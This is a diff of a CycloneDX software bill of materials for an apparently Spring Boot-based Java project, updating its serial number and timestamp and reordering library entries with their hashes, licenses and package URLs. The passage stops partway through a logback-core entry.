@@ -1,10 +1,10 @@
 {
   "bomFormat": "CycloneDX",
   "specVersion": "1.5",
-  "serialNumber": "urn:uuid:939ea3d5-1b82-43a2-9c9f-eba22e79615f",
+  "serialNumber": "urn:uuid:d16f0886-4705-452a-a11b-7909f5213dad",
   "version": 1,
   "metadata": {
-    "timestamp": "2026-12-03T16:55:56Z",
+    "timestamp": "2026-12-04T08:51:39Z",
     "tools": {
       "components": [
         {
@@ -48,63 +48,6 @@
         {
           "type": "vcs",
           "url": "https://github.com/spring-projects/spring-boot/GITB"
-        }
-      ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "73c5a1d4-0fc1-4ed7-982e-f257f97139bc",
-      "group": "org.ow2.asm",
-      "name": "asm",
-      "version": "9.10.1",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "9cb72080438acf27f2607002e1444a7b"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "ada2141c0cc52ee8f5c48cd5fa4ce0e794f22236"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "ed825d10ab1399c8c0cb669e688cf0c8c82629b4c8399b58352b68e92ca10fcb"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "451863dca686c04151bef6e632df2ee3c8c67ca97d191cdee3d7c4f9350f8a096011cadc1c79b4ba012b3f2179ef2bbe"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "8db6efa37d4d569bf2b95d90931b8064f87ed928d20bbf8d8e7fa6182e9a11d32e6a2cc034a3d173a38ee70ce2ea9f20f52f9d8730d9401d2bc6060674c18928"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "e37aa694329cbbfcd0a81a735270166386aceff3797af2c391fd8484baa5a576"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "1d660ebc24411c38b0928b543f402e7cb09747b7c522047f36b57865acfb83d25c9348c1d70af78e3d26e1ad220f10055d63eeb2965f7b6966cb2fbd29b47671"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "faa7b5fa7a5fefaae6d320ad43c09d588d6deecd41b2a3ebec36a4143a2b90373b2d01936c0733413a01f451c9740bc8"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "BSD-3-Clause",
-            "url": "https://asm.ow2.io/license.html"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.ow2.asm/asm@9.10.1",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "http://asm.ow2.io/"
         }
       ]
     },
@@ -175,6 +118,63 @@
         {
           "type": "vcs",
           "url": "https://gitlab.ow2.org/asm/asm/"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "73c5a1d4-0fc1-4ed7-982e-f257f97139bc",
+      "group": "org.ow2.asm",
+      "name": "asm",
+      "version": "9.10.1",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "9cb72080438acf27f2607002e1444a7b"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "ada2141c0cc52ee8f5c48cd5fa4ce0e794f22236"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "ed825d10ab1399c8c0cb669e688cf0c8c82629b4c8399b58352b68e92ca10fcb"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "451863dca686c04151bef6e632df2ee3c8c67ca97d191cdee3d7c4f9350f8a096011cadc1c79b4ba012b3f2179ef2bbe"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "8db6efa37d4d569bf2b95d90931b8064f87ed928d20bbf8d8e7fa6182e9a11d32e6a2cc034a3d173a38ee70ce2ea9f20f52f9d8730d9401d2bc6060674c18928"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "e37aa694329cbbfcd0a81a735270166386aceff3797af2c391fd8484baa5a576"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "1d660ebc24411c38b0928b543f402e7cb09747b7c522047f36b57865acfb83d25c9348c1d70af78e3d26e1ad220f10055d63eeb2965f7b6966cb2fbd29b47671"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "faa7b5fa7a5fefaae6d320ad43c09d588d6deecd41b2a3ebec36a4143a2b90373b2d01936c0733413a01f451c9740bc8"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "BSD-3-Clause",
+            "url": "https://asm.ow2.io/license.html"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.ow2.asm/asm@9.10.1",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "http://asm.ow2.io/"
         }
       ]
     },
@@ -450,57 +450,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "d3b96b78-e20a-404f-8dd3-9b714dd100e4",
-      "group": "org.apache.xmlgraphics",
-      "name": "batik-svggen",
-      "version": "1.17",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "d046a35fe073d3fbf26ef8422d49941b"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "2ecd4a5ab064e89172fbdd025c422e04a57a1024"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "108f725ffe135dca566d925f3ace26a5f80399f288ca190561805dec28005d63"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "60f1973c04e59003580ef772831840d15c8c8379d9911685d88467510aec7e1cd3ef01d9b7e32c4f52b2db7e96b183e3"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "84460b0cb433dcd673c0373a0d19e09bdbce9320d393a3f65e4d2b50f933579a70c8d08a959347c53e36ce7516d18ae79ab3fcde019f2d840d3b0155ddcdc585"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "0e007b13d9b5448587b02cadc33a0fafed852669f8f436f840df4f551cf124a7"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "bc4fa94ea80f79e2d550697471d90e3788da622b8c2e7f28a16c8485b44741cd4d81be8822a54ffca0535810748c96b77fcbb69be64c83d8656f16427207aba7"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "4fd6ba13aef4368a4f057cf01f34d6acaa948d01eb7832607a4b633b87a884df6b4d216023e4999de341392eb7423c7f"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.apache.xmlgraphics/batik-svggen@1.17"
-    },
-    {
-      "type": "library",
       "bom-ref": "ee7f99b6-1e7b-414a-a550-c1e5c785344d",
       "group": "org.apache.xmlgraphics",
       "name": "batik-svggen",
@@ -563,6 +512,57 @@
           "url": "scm:svn:https://svn.apache.org/repos/asf/xmlgraphics/batik/trunk/batik-svggen/"
         }
       ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "d3b96b78-e20a-404f-8dd3-9b714dd100e4",
+      "group": "org.apache.xmlgraphics",
+      "name": "batik-svggen",
+      "version": "1.17",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "d046a35fe073d3fbf26ef8422d49941b"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "2ecd4a5ab064e89172fbdd025c422e04a57a1024"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "108f725ffe135dca566d925f3ace26a5f80399f288ca190561805dec28005d63"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "60f1973c04e59003580ef772831840d15c8c8379d9911685d88467510aec7e1cd3ef01d9b7e32c4f52b2db7e96b183e3"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "84460b0cb433dcd673c0373a0d19e09bdbce9320d393a3f65e4d2b50f933579a70c8d08a959347c53e36ce7516d18ae79ab3fcde019f2d840d3b0155ddcdc585"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "0e007b13d9b5448587b02cadc33a0fafed852669f8f436f840df4f551cf124a7"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "bc4fa94ea80f79e2d550697471d90e3788da622b8c2e7f28a16c8485b44741cd4d81be8822a54ffca0535810748c96b77fcbb69be64c83d8656f16427207aba7"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "4fd6ba13aef4368a4f057cf01f34d6acaa948d01eb7832607a4b633b87a884df6b4d216023e4999de341392eb7423c7f"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.apache.xmlgraphics/batik-svggen@1.17"
     },
     {
       "type": "library",
@@ -1036,63 +1036,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "97487653-3917-4bd7-b359-f10e7366e402",
-      "group": "commons-codec",
-      "name": "commons-codec",
-      "version": "1.20.0",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "3fb10a4c7cc664241cc4ca8a0e10b0b8"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "6a671d1c456a875ff61abec63216f754078bb0ed"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "6af66595f9f6a7bb58ce66518d6888d40b547c366d2262f06676eee19528ff66"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "7fe601e80a50fde9085da26dc45f34c4c53117357755a41097546dd0d0be781665d4e0ef9c71a96177caea7794366e49"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "6a71738f99031685050aadf8579a6ff67ae5fa5b779d7f35e6b9fffcdd524c29ce6d9ba055f2a88b481e80552ae9e61daf09ae8f467c048afb475a763a643097"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "9c609bbbc0842a2699f8237fb87d6aba984b11cbf94876b1a8c58000b13b3af2"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "fde70430f4279c6f09c60091dcb16576f4f6bc204871f548a428a6e7a0434b799726cbcdf8ad60c6953006cebad911aca14065c0e69b4d8da3289aee2de8e6d1"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "bb89bd7ccad8b1fed73b1018909aeb2bc8e0bfab087a7b5bed682db81c6fe01715dad87a5b6b99bc9f80245e7939637c"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/commons-codec/commons-codec@1.20.0",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://commons.apache.org/proper/commons-codec/"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "407a92e9-97dd-47f2-9c5f-3911391ef7c0",
       "group": "commons-codec",
       "name": "commons-codec",
@@ -1162,6 +1105,63 @@
         {
           "type": "vcs",
           "url": "https://github.com/apache/commons-codec"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "97487653-3917-4bd7-b359-f10e7366e402",
+      "group": "commons-codec",
+      "name": "commons-codec",
+      "version": "1.20.0",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "3fb10a4c7cc664241cc4ca8a0e10b0b8"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "6a671d1c456a875ff61abec63216f754078bb0ed"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "6af66595f9f6a7bb58ce66518d6888d40b547c366d2262f06676eee19528ff66"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "7fe601e80a50fde9085da26dc45f34c4c53117357755a41097546dd0d0be781665d4e0ef9c71a96177caea7794366e49"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "6a71738f99031685050aadf8579a6ff67ae5fa5b779d7f35e6b9fffcdd524c29ce6d9ba055f2a88b481e80552ae9e61daf09ae8f467c048afb475a763a643097"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "9c609bbbc0842a2699f8237fb87d6aba984b11cbf94876b1a8c58000b13b3af2"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "fde70430f4279c6f09c60091dcb16576f4f6bc204871f548a428a6e7a0434b799726cbcdf8ad60c6953006cebad911aca14065c0e69b4d8da3289aee2de8e6d1"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "bb89bd7ccad8b1fed73b1018909aeb2bc8e0bfab087a7b5bed682db81c6fe01715dad87a5b6b99bc9f80245e7939637c"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/commons-codec/commons-codec@1.20.0",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://commons.apache.org/proper/commons-codec/"
         }
       ]
     },
@@ -1416,6 +1416,63 @@
     },
     {
       "type": "library",
+      "bom-ref": "32a8e229-6a7a-4519-ab28-8820894d7c3b",
+      "group": "org.apache.cxf",
+      "name": "cxf-rt-wsdl",
+      "version": "4.2.2",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "9d503545bb4b39c33d2dc26f1a8ea418"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "aa9e3d638e16262fc85da89c28bd934c8ba11045"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "505330feab108a3001b4b0b2199efd253188913dc87c27694f7d7a52383fad98"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "4458dc9ea8cad70fadcc09e02e31013a2d1f7d088ac2c370542de66d6daea610d60b356312f1d5f770d57e0989fdd74d"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "cdd19803e6b3572f36dbfec6dce2f3756cfe1b132d7c032ad464bc1ef7ff32965d9baba13be9af07366cb8bb8bb8639fef917691ec9479b040d429ac90a575eb"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "9954f59406f7a64ab5bc4b03910a121f71c4e217e0d694d59320c19fb5109519"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "2c67865abc8427bddd618793d7501f758b001b10b109ee8796337f50f08f38da764dc4cf484cd1b0e77de4bdbb4c7fdf434263eddcc6ffda4d070e2cfa699e11"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "1b4612c89faf310a3fe42e9fbe65abcf3c65898c59060659fc5a86c3d066cdb4cde064986056d7e77f600e137b9c7727"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.apache.cxf/cxf-rt-wsdl@4.2.2?type=bundle",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://cxf.apache.org"
+        }
+      ]
+    },
+    {
+      "type": "library",
       "bom-ref": "36168ad4-34ba-4826-a4a8-8cee9454576f",
       "group": "org.apache.cxf",
       "name": "cxf-rt-wsdl",
@@ -1485,63 +1542,6 @@
         {
           "type": "vcs",
           "url": "https://gitbox.apache.org/repos/asf?p=cxf.git/cxf-parent/cxf-rt-wsdl"
-        }
-      ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "32a8e229-6a7a-4519-ab28-8820894d7c3b",
-      "group": "org.apache.cxf",
-      "name": "cxf-rt-wsdl",
-      "version": "4.2.2",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "9d503545bb4b39c33d2dc26f1a8ea418"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "aa9e3d638e16262fc85da89c28bd934c8ba11045"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "505330feab108a3001b4b0b2199efd253188913dc87c27694f7d7a52383fad98"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "4458dc9ea8cad70fadcc09e02e31013a2d1f7d088ac2c370542de66d6daea610d60b356312f1d5f770d57e0989fdd74d"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "cdd19803e6b3572f36dbfec6dce2f3756cfe1b132d7c032ad464bc1ef7ff32965d9baba13be9af07366cb8bb8bb8639fef917691ec9479b040d429ac90a575eb"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "9954f59406f7a64ab5bc4b03910a121f71c4e217e0d694d59320c19fb5109519"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "2c67865abc8427bddd618793d7501f758b001b10b109ee8796337f50f08f38da764dc4cf484cd1b0e77de4bdbb4c7fdf434263eddcc6ffda4d070e2cfa699e11"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "1b4612c89faf310a3fe42e9fbe65abcf3c65898c59060659fc5a86c3d066cdb4cde064986056d7e77f600e137b9c7727"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "https://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.apache.cxf/cxf-rt-wsdl@4.2.2?type=bundle",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://cxf.apache.org"
         }
       ]
     },
@@ -2169,6 +2169,63 @@
     },
     {
       "type": "library",
+      "bom-ref": "038d5ed4-1b01-4294-ad25-d795b5ee3740",
+      "group": "com.sun.xml.bind",
+      "name": "jaxb-core",
+      "version": "4.0.6",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "3455169e66654fa6c709aac57a360751"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "e3e1a6a8b0bb31c4304118a18bafa06cfb19a03c"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "22b7e93e9e25cf1264fd436e0ffaa54bb05aa8b076acbee1a5325386cb8f80b8"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "1be3963b6afcd1e12c350df8d8d129ffdb36659490ec03bd9008c56fbd43ae552b840155adedd565eb22935b9c7b8ed1"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "aa39f015924e58b764bde81e1215e22fdb16e79b7b78b690710e5f409e310b223ed46bf8b624d7cf3a5b7ec4c73881c75c7f27838d25643028b24ce18cc78d85"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "5145ad5983b2fee768faf49cf3e57a874583aef2fc0b04441d9753f0b0c64e4e"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "11387c6438b691cc5884e6f1e281e69662ebc6888e56211a57a077fddf1f35e16570ae866f10b4cdb7907f39fc4f8eff182c583157ae26b6b8e815ff3e822d30"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "06cf554b13da9e7ec84a8e9a8c7c2b996a72c5423021a5ccd362580cb8fb835c3130a23c479877b94faf851617922d85"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "BSD-3-Clause",
+            "url": "http://www.eclipse.org/org/documents/edl-v10.php"
+          }
+        }
+      ],
+      "purl": "pkg:maven/com.sun.xml.bind/jaxb-core@4.0.6",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://eclipse-ee4j.github.io/jaxb-ri/"
+        }
+      ]
+    },
+    {
+      "type": "library",
       "bom-ref": "ecbd0acf-c546-4235-9564-fedd1fed0075",
       "group": "com.sun.xml.bind",
       "name": "jaxb-core",
@@ -2233,63 +2290,6 @@
         {
           "type": "vcs",
           "url": "https://github.com/eclipse-ee4j/jaxb-ri.git/jaxb-bundles/jaxb-core"
-        }
-      ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "038d5ed4-1b01-4294-ad25-d795b5ee3740",
-      "group": "com.sun.xml.bind",
-      "name": "jaxb-core",
-      "version": "4.0.6",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "3455169e66654fa6c709aac57a360751"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "e3e1a6a8b0bb31c4304118a18bafa06cfb19a03c"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "22b7e93e9e25cf1264fd436e0ffaa54bb05aa8b076acbee1a5325386cb8f80b8"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "1be3963b6afcd1e12c350df8d8d129ffdb36659490ec03bd9008c56fbd43ae552b840155adedd565eb22935b9c7b8ed1"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "aa39f015924e58b764bde81e1215e22fdb16e79b7b78b690710e5f409e310b223ed46bf8b624d7cf3a5b7ec4c73881c75c7f27838d25643028b24ce18cc78d85"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "5145ad5983b2fee768faf49cf3e57a874583aef2fc0b04441d9753f0b0c64e4e"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "11387c6438b691cc5884e6f1e281e69662ebc6888e56211a57a077fddf1f35e16570ae866f10b4cdb7907f39fc4f8eff182c583157ae26b6b8e815ff3e822d30"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "06cf554b13da9e7ec84a8e9a8c7c2b996a72c5423021a5ccd362580cb8fb835c3130a23c479877b94faf851617922d85"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "BSD-3-Clause",
-            "url": "http://www.eclipse.org/org/documents/edl-v10.php"
-          }
-        }
-      ],
-      "purl": "pkg:maven/com.sun.xml.bind/jaxb-core@4.0.6",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://eclipse-ee4j.github.io/jaxb-ri/"
         }
       ]
     },
@@ -2568,67 +2568,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "22809b08-641b-4591-8bb4-8935ad5ff128",
-      "group": "net.minidev",
-      "name": "json-smart",
-      "version": "2.5.2",
-      "description": "JSON (JavaScript Object Notation) is a lightweight data-interchange format. It is easy for humans to read and write. It is easy for machines to parse and generate. It is based on a subset of the JavaScript Programming Language, Standard ECMA-262 3rd Edition - December 1999. JSON is a text format that is completely language independent but uses conventions that are familiar to programmers of the C-family of languages, including C, C++, C#, Java, JavaScript, Perl, Python, and many others. These properties make JSON an ideal data-interchange language.",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "e3ad34c55c0d2627255f79f4411c6bdd"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "95d166b18f95907be0f46cdb9e1c0695eed03387"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "4fbdedb0105cedc7f766b95c297d2e88fb6a560da48f3bbaa0cc538ea8b7bf71"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "25562d80d717cde53ae3c8049f14fb74a85c86ef14ece2e8136b604edbd3a67df8a46628dc36e6a07dcf5949d9ce1451"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "087931c6f254c7e54ff75b6e94983d062b62b68356a988a5ed276819bcb4fafbad2f0bbc363e16c8daa09ed8189241f08eff6e8e5f5f3ddc770b541d96fc8e2d"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "e387c386e5f81247ea4add698626d06e8a2c2fe5768b7440a0fd6fb56ad99d75"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "aa2a4c9daa3bff63615ed483e9faa978b0131758c541a9591e6da8186af73d32f73a38e954272f2f0aa1606b38555f6471ea232eebc146a4fb83151bbae60484"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "3aaa1b156a994fa858f7e46c1ebedebe9063e9afbd72c9ca886dd41f3c4ca8dcdd6dd457daa5ed167929d3741aed075c"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0"
-          }
-        }
-      ],
-      "purl": "pkg:maven/net.minidev/json-smart@2.5.2?type=jar",
-      "externalReferences": [
-        {
-          "type": "website",
-          "url": "https://urielch.github.io/"
-        },
-        {
-          "type": "vcs",
-          "url": "https://github.com/netplex/json-smart-v2"
-        }
-      ]
-    },
-    {
-      "type": "library",
       "bom-ref": "1f68d431-0084-411f-9527-a48aad37a4b5",
       "group": "net.minidev",
       "name": "json-smart",
@@ -2686,58 +2625,62 @@
     },
     {
       "type": "library",
-      "bom-ref": "2c0edd90-619d-4966-89fe-5e55b6a5d8da",
-      "group": "org.jsoup",
-      "name": "jsoup",
-      "version": "1.15.4",
+      "bom-ref": "22809b08-641b-4591-8bb4-8935ad5ff128",
+      "group": "net.minidev",
+      "name": "json-smart",
+      "version": "2.5.2",
+      "description": "JSON (JavaScript Object Notation) is a lightweight data-interchange format. It is easy for humans to read and write. It is easy for machines to parse and generate. It is based on a subset of the JavaScript Programming Language, Standard ECMA-262 3rd Edition - December 1999. JSON is a text format that is completely language independent but uses conventions that are familiar to programmers of the C-family of languages, including C, C++, C#, Java, JavaScript, Perl, Python, and many others. These properties make JSON an ideal data-interchange language.",
       "scope": "required",
       "hashes": [
         {
           "alg": "MD5",
-          "content": "642bc7d013d5c950fbdf90d9bfffc246"
+          "content": "e3ad34c55c0d2627255f79f4411c6bdd"
         },
         {
           "alg": "SHA-1",
-          "content": "cd56eb47dcd4590ef6451f87e5ec33bddd1a9a51"
+          "content": "95d166b18f95907be0f46cdb9e1c0695eed03387"
         },
         {
           "alg": "SHA-256",
-          "content": "006830d0797710408de5589c18d864343c0ef1a3a0c603c9cb138c943b67d9a4"
+          "content": "4fbdedb0105cedc7f766b95c297d2e88fb6a560da48f3bbaa0cc538ea8b7bf71"
         },
         {
           "alg": "SHA-384",
-          "content": "fa81a6f2bd9e26b224cc646789e277e24cf2a2cbd28f8d1ca1c3c3c4ef902c30d1382bfb4740de32214cd23c5bb92898"
+          "content": "25562d80d717cde53ae3c8049f14fb74a85c86ef14ece2e8136b604edbd3a67df8a46628dc36e6a07dcf5949d9ce1451"
         },
         {
           "alg": "SHA-512",
-          "content": "bd36ea804bd42c89c2fef8dae5dec1e4bb81c339d5994fbfbc6b9bed547ad258ae130d723659aa5ffffe7ed9d0957cc022df67ab56ab13385ee621b03d51569e"
+          "content": "087931c6f254c7e54ff75b6e94983d062b62b68356a988a5ed276819bcb4fafbad2f0bbc363e16c8daa09ed8189241f08eff6e8e5f5f3ddc770b541d96fc8e2d"
         },
         {
           "alg": "SHA3-256",
-          "content": "026debe59b49c73968281c2f4097919a0c0d9cd7308ab957953bcbf12514af2a"
+          "content": "e387c386e5f81247ea4add698626d06e8a2c2fe5768b7440a0fd6fb56ad99d75"
         },
         {
           "alg": "SHA3-512",
-          "content": "968e86134f47cb93258b51bf599e7e44f18436c57b2eb7146c298e7c27867f366ea9f7f6b0c37ab201720b4bee8ed88fd702a8363201e91811a951c1c95afa10"
+          "content": "aa2a4c9daa3bff63615ed483e9faa978b0131758c541a9591e6da8186af73d32f73a38e954272f2f0aa1606b38555f6471ea232eebc146a4fb83151bbae60484"
         },
         {
           "alg": "SHA3-384",
-          "content": "1f45d1fd18e44051320a55bbdfb754170fd4d38d4f950a441ab7a76bd5a58a5c6172729d384f42922bd6542a96c521b9"
+          "content": "3aaa1b156a994fa858f7e46c1ebedebe9063e9afbd72c9ca886dd41f3c4ca8dcdd6dd457daa5ed167929d3741aed075c"
         }
       ],
       "licenses": [
         {
           "license": {
-            "name": "The MIT License",
-            "url": "https://jsoup.org/license"
+            "id": "Apache-2.0"
           }
         }
       ],
-      "purl": "pkg:maven/org.jsoup/jsoup@1.15.4",
+      "purl": "pkg:maven/net.minidev/json-smart@2.5.2?type=jar",
       "externalReferences": [
         {
           "type": "website",
-          "url": "https://jsoup.org/"
+          "url": "https://urielch.github.io/"
+        },
+        {
+          "type": "vcs",
+          "url": "https://github.com/netplex/json-smart-v2"
         }
       ]
     },
@@ -2803,6 +2746,63 @@
         {
           "type": "vcs",
           "url": "https://github.com/jhy/jsoup"
+        }
+      ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "2c0edd90-619d-4966-89fe-5e55b6a5d8da",
+      "group": "org.jsoup",
+      "name": "jsoup",
+      "version": "1.15.4",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "642bc7d013d5c950fbdf90d9bfffc246"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "cd56eb47dcd4590ef6451f87e5ec33bddd1a9a51"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "006830d0797710408de5589c18d864343c0ef1a3a0c603c9cb138c943b67d9a4"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "fa81a6f2bd9e26b224cc646789e277e24cf2a2cbd28f8d1ca1c3c3c4ef902c30d1382bfb4740de32214cd23c5bb92898"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "bd36ea804bd42c89c2fef8dae5dec1e4bb81c339d5994fbfbc6b9bed547ad258ae130d723659aa5ffffe7ed9d0957cc022df67ab56ab13385ee621b03d51569e"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "026debe59b49c73968281c2f4097919a0c0d9cd7308ab957953bcbf12514af2a"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "968e86134f47cb93258b51bf599e7e44f18436c57b2eb7146c298e7c27867f366ea9f7f6b0c37ab201720b4bee8ed88fd702a8363201e91811a951c1c95afa10"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "1f45d1fd18e44051320a55bbdfb754170fd4d38d4f950a441ab7a76bd5a58a5c6172729d384f42922bd6542a96c521b9"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "name": "The MIT License",
+            "url": "https://jsoup.org/license"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.jsoup/jsoup@1.15.4",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://jsoup.org/"
         }
       ]
     },
@@ -3183,6 +3183,57 @@
     },
     {
       "type": "library",
+      "bom-ref": "e967ece2-1d6d-43f4-a05d-2e0ef421b73f",
+      "group": "ch.qos.logback",
+      "name": "logback-core",
+      "version": "1.5.22",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "a001d8dfa6910cbeb38fa7714778a046"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "7c3ee4420b36bd499fa4f9f18a81d54a64fe0218"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "7561b7a525364612966ff3823f8c62a81a3262742d455301f479273ef55570b8"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "916427352b8cba45b04c5b9f2dbc87c52ef49e19b3ee8de2c7e07a7da51cb302a45d526e648b53d9f5467e8466100f79"
+        },
+        {
